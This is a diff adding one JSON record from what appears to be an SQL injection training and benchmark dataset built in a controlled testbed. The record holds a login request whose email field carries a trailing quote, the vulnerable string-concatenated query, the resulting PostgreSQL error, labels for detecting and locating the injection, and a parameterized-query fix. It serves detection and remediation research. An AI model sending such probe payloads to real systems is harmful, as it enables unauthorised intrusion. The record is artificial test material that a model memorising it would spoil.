@@ -1,0 +1,328 @@
+{
+  "metadata": {
+    "case_id": "SQLI-M32K-V2-7BBE59A1D72389D9",
+    "schema_version": "2.0",
+    "source_origin": "controlled_testbed",
+    "collection_mode": "real_execution",
+    "architecture_type": "modern_api",
+    "injection_surface": "json_body",
+    "attack_family": "SQL Injection",
+    "sample_type": "single_request",
+    "test_split": "train",
+    "split_assignments": {
+      "payload_heldout": "train",
+      "target_heldout": "test"
+    },
+    "payload_group_id": "payload-public-error-quotebreak-email-001",
+    "target_group_id": "tg-349f0f3254956797a58a",
+    "query_template_id": "qt-66f6148599ca8efe4e5b",
+    "endpoint_group_id": "eg-878ee0715153d1cc7e7c",
+    "attempt_group_id": "pair-03c7f114aabffa2b19b4",
+    "creation_timestamp": "2026-09-20T15:02:03.867Z"
+  },
+  "task_schema": {
+    "detection": {
+      "enabled": true,
+      "input_fields": [
+        "input.request"
+      ],
+      "target_fields": [
+        "label.is_attack"
+      ]
+    },
+    "classification": {
+      "enabled": true,
+      "input_fields": [
+        "input.request"
+      ],
+      "target_fields": [
+        "label.attack_type"
+      ]
+    },
+    "localization": {
+      "enabled": true,
+      "input_fields": [
+        "input.request"
+      ],
+      "target_fields": [
+        "label.injection_point"
+      ]
+    },
+    "explanation": {
+      "enabled": true,
+      "input_fields": [
+        "input.request",
+        "input.observations.client_visible"
+      ],
+      "target_fields": [
+        "label.evidence_trace",
+        "label.explanation"
+      ]
+    },
+    "remediation": {
+      "enabled": true,
+      "input_fields": [
+        "input.code_context",
+        "label.injection_point"
+      ],
+      "target_fields": [
+        "label.remediation"
+      ]
+    },
+    "exploitation": {
+      "enabled": true,
+      "input_fields": [
+        "input.target_brief",
+        "input.target_profile",
+        "input.environment",
+        "input.security_controls",
+        "label.injection_point"
+      ],
+      "target_fields": [
+        "label.payload",
+        "label.exploitation_rationale",
+        "label.attack_success",
+        "label.goal_achieved",
+        "label.failure_reason"
+      ]
+    }
+  },
+  "input": {
+    "request": "POST /api/auth/login HTTP/1.1\nHost: target.internal:3001\nContent-Type: application/json\nContent-Length: 55\n\n{\"email\":\"charlie@corp.local'\",\"password\":\"Pass6word!\"}",
+    "code_context": "const sql = `SELECT id, username, role FROM users WHERE email='${email}' AND password=md5('${password}')`;",
+    "environment": {
+      "os": "Ubuntu 22.04",
+      "runtime": "Node.js 20",
+      "framework": "Express 4",
+      "database": "PostgreSQL",
+      "database_version": "14",
+      "knowledge_source": "provided_target_profile",
+      "knowledge_confidence": 1.0
+    },
+    "target_profile": {
+      "sql_context": "string",
+      "quote_context": "single_quoted",
+      "parameter_data_type": "string",
+      "database_dialect": "postgresql",
+      "sink_type": "where_clause",
+      "query_operation": "select",
+      "knowledge_source": "provided_target_profile"
+    },
+    "security_controls": {
+      "waf_present": false,
+      "waf_vendor": null,
+      "blocked_keywords": [],
+      "max_payload_length": null,
+      "input_validation": null
+    },
+    "target_brief": {
+      "goal": "injection_confirmation",
+      "target_schema": null,
+      "constraints": [
+        "single_step_payload_generation"
+      ],
+      "authorization_scope": "controlled_testbed_only"
+    },
+    "observations": {
+      "client_visible": {
+        "baseline": {
+          "observation_id": "obs-65a4d7a54fcac9a7a06a",
+          "request_variant": "benign_baseline",
+          "request": "POST /api/auth/login HTTP/1.1\nHost: target.internal:3001\nContent-Type: application/json\nContent-Length: 50\n\n{\"email\":\"dev@corp.local\",\"password\":\"Pass6word!\"}",
+          "status_code": 200,
+          "latency_ms": 10.0,
+          "body_size_bytes": 2,
+          "response_body_snippet": "[]",
+          "snippet_truncated": false,
+          "response_fingerprint": "sha256:4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945"
+        },
+        "probes": [
+          {
+            "observation_id": "obs-83b7af0d6f75778a29a0",
+            "request_variant": "error_probe",
+            "request": "POST /api/auth/login HTTP/1.1\nHost: target.internal:3001\nContent-Type: application/json\nContent-Length: 55\n\n{\"email\":\"charlie@corp.local'\",\"password\":\"Pass6word!\"}",
+            "status_code": 500,
+            "latency_ms": 6.0,
+            "body_size_bytes": 0,
+            "response_body_snippet": "syntax error at or near \"Pass6word\"",
+            "snippet_truncated": false,
+            "response_fingerprint": "sha256:14dca837f00bdd8b21515dc1f833c24be93c0b71d24187d54be110180ccb9dc8"
+          }
+        ],
+        "response_diff_summary": null
+      }
+    }
+  },
+  "label": {
+    "is_attack": true,
+    "target_vulnerable": true,
+    "vulnerability_evidence": {
+      "evidence_type": "error_signature_confirmed",
+      "observation_refs": [
+        "obs-83b7af0d6f75778a29a0"
+      ],
+      "note": "The referenced client-visible observations satisfy the predeclared injection oracle."
+    },
+    "attack_success": true,
+    "goal_achieved": true,
+    "success_level": "injection_confirmed",
+    "failure_reason": null,
+    "negative_type": null,
+    "attack_type": "error_based",
+    "injection_point": {
+      "parameter": "email",
+      "location": "json_body",
+      "json_path": "$.email"
+    },
+    "payload": "charlie@corp.local'",
+    "evidence_trace": [
+      {
+        "step": 1,
+        "observation_refs": [
+          "obs-65a4d7a54fcac9a7a06a"
+        ],
+        "observation": "Baseline returned HTTP 200 with 2 bytes in 10.00 ms.",
+        "inference": "This establishes the endpoint's client-visible baseline.",
+        "next_action": "Compare the authorized attack probe with its required control probe.",
+        "confidence": 1.0
+      },
+      {
+        "step": 2,
+        "observation_refs": [
+          "obs-83b7af0d6f75778a29a0"
+        ],
+        "observation": "error_probe status=500 size=0 latency=6.00ms",
+        "inference": "The predeclared error_based oracle passed.",
+        "next_action": null,
+        "confidence": 1.0
+      }
+    ],
+    "explanation": {
+      "summary": "The request contains a error_based SQL injection attempt; the runtime oracle confirmed injection.",
+      "uncertainties": [],
+      "unsupported_claims": []
+    },
+    "exploitation_rationale": {
+      "sql_context_assumption": "Use the provided single_quoted string context.",
+      "payload_strategy": "Apply the error_based technique compatible with postgresql.",
+      "expected_observable": "Use the predeclared injection oracle; do not infer success from HTTP 200 alone."
+    },
+    "remediation": {
+      "summary": "The email value reaches SQL structure. Replace concatenation with a parameterized query.",
+      "parameterized_query_example": "Execute the same query with placeholder $1 and bind email separately.",
+      "input_validation": "Validate email against its declared string business type before querying.",
+      "verification_test": "Replay the attack payload and require that it is rejected or treated only as data while valid requests remain functional."
+    },
+    "execution_trace": {
+      "request_id": "61295db397ec46f1",
+      "session_id": null,
+      "server_log_id": "nodejs-api:61295db397ec46f1",
+      "db_trace_id": "db-60d36c28f5eaada0963e",
+      "capture_timestamp": "2026-09-20T15:02:03.867Z",
+      "status_code": 500,
+      "latency_ms": 1.0,
+      "db_query": "SELECT id, username, email, role FROM users WHERE email='charlie@corp.local'' AND password=md5('Pass6word!')",
+      "query_fingerprint": "sha256:66f6148599ca8efe4e5b1718991e578f01b25dd85918acfd1a69ab5ba61ae1d7",
+      "db_error": "syntax error at or near \"Pass6word\"",
+      "response_indicator": null,
+      "response_body_snippet": "syntax error at or near \"Pass6word\"",
+      "snippet_truncated": false,
+      "response_diff_summary": null,
+      "blind_true_size": null,
+      "blind_false_size": null,
+      "injection_oracle": {
+        "oracle_type": "error_signature",
+        "verification_mode": "database_error_signature",
+        "rule": "a database-specific error signature is present in the captured error/response",
+        "observed_value": "syntax error",
+        "threshold": "database_error_regex",
+        "passed": true
+      },
+      "goal_oracle": {
+        "goal": "injection_confirmation",
+        "rule": "goal oracle passes only when injection is confirmed and the predeclared goal indicator is observed",
+        "observed_value": "injection_oracle.passed=True",
+        "passed": true
+      }
+    }
+  },
+  "attack_context": {
+    "sql_context": "string",
+    "quote_context": "single_quoted",
+    "sink_type": "where_clause",
+    "parameter_data_type": "string",
+    "database_dialect": "postgresql",
+    "query_operation": "select",
+    "objective": "injection_confirmation",
+    "candidate_role": null,
+    "candidate_rank": null,
+    "paired_candidate_case_ids": []
+  },
+  "evaluation": {
+    "difficulty_score": 0.9549,
+    "difficulty_formula": "0.35*value_resemblance + 0.15*charclass_affinity + 0.10*length_conformity + 0.40*query_subtlety",
+    "stealth_components": {
+      "value_resemblance": 0.9474,
+      "charclass_affinity": 0.9474,
+      "length_conformity": 0.8125,
+      "query_subtlety": 1.0,
+      "request_camouflage": 0.9448
+    },
+    "stealth_coverage": 1.0,
+    "evasion_complexity": 0.24,
+    "evasion_components": {
+      "obfuscation": 0.05,
+      "defense_strength": 0.5,
+      "context_complexity": 0.3
+    },
+    "concept_tags": [
+      "sql_injection",
+      "error-based",
+      "taint_flow",
+      "query_concatenation"
+    ]
+  },
+  "contrastive": {
+    "pair_case_id": "SQLI-M32K-V2-E45A46032B6A1D6B",
+    "benign_request": "POST /api/auth/login HTTP/1.1\nHost: target.internal:3001\nContent-Type: application/json\nContent-Length: 50\n\n{\"email\":\"dev@corp.local\",\"password\":\"Pass6word!\"}",
+    "benign_label": false,
+    "negative_type": "ordinary_benign",
+    "pairing_type": "single_field_delta",
+    "delta_field": "email",
+    "delta_location": "json_body",
+    "single_field_delta_verified": true,
+    "benign_observation_id": "obs-65a4d7a54fcac9a7a06a"
+  },
+  "provenance": {
+    "generation_method": "v2_clone_real_benign_single_field",
+    "injector_version": "low-signal-2.0.0",
+    "formatter_version": "2.0.0",
+    "scorer_version": "stealth-2.1.0",
+    "validator_version": "2.0.0",
+    "prompt_template_version": "trainview-2.0.0",
+    "random_seed": 9011,
+    "source_ref": {
+      "name": "same bare trailing-quote technique as public-error-quotebreak-username-001, targeting nodejs-api's POST /api/auth/login (PostgreSQL) instead of the MySQL apps' username field, reusing the real seeded account 'charlie@corp.local' (from pipeline/testbed/init-db/postgres/init.sql). server.js builds \"...WHERE email='<value>' AND password=md5('...')\" (verified by reading the source); the same unterminated-string mechanism applies, and PostgreSQL's driver reports 'syntax error at or near ...' which matches oracle_evaluator.py's ERROR_SIGNATURE regex",
+      "commit": "fc207d22147cc1addc4d67d86720b351833a4a6a",
+      "sha256": null
+    },
+    "mutation_history": [
+      {
+        "field": "email",
+        "before": "dev@corp.local",
+        "after": "charlie@corp.local'",
+        "operation": "single_field_injection"
+      }
+    ]
+  },
+  "quality_assurance": {
+    "schema_valid": true,
+    "payload_present_in_request": true,
+    "payload_presence_verified": true,
+    "trace_link_verified": true,
+    "success_semantics_verified": true,
+    "evidence_grounding_verified": true,
+    "single_field_delta_verified": true,
+    "review_status": "auto_passed"
+  }
+}
